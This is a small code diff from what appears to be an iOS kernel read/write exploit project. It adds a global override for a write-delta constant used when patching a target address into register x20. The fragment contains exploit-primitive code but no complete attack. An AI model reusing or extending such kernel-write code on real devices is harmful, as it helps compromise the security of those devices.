@@ -26,6 +26,7 @@ static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
 
 // v96: test flag — bypass daemon redirect in zero64AtAddress to use real zero carrier
 BOOL gForceNativeZero = NO;
+uint32_t gF2BDelta20 = 0;
 
 static const uint64_t kScratchChildAOffset = 0x800ULL;
 static const uint64_t kScratchChildBOffset = 0xa00ULL;
@@ -2712,7 +2713,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint32_t vhi = (uint32_t)(value >> 32);
     uint32_t zero = 0;
     uint32_t delta28 = kF2B_WRITE_DELTA28;
-    uint32_t delta20 = kF2B_WRITE_DELTA20;
+    uint32_t delta20 = gF2BDelta20 ? gF2BDelta20 : kF2B_WRITE_DELTA20;
 
     // Patch x20 (target address)
     uint32_t s_x20_lo = kF2B_SLOT_X20_LO;
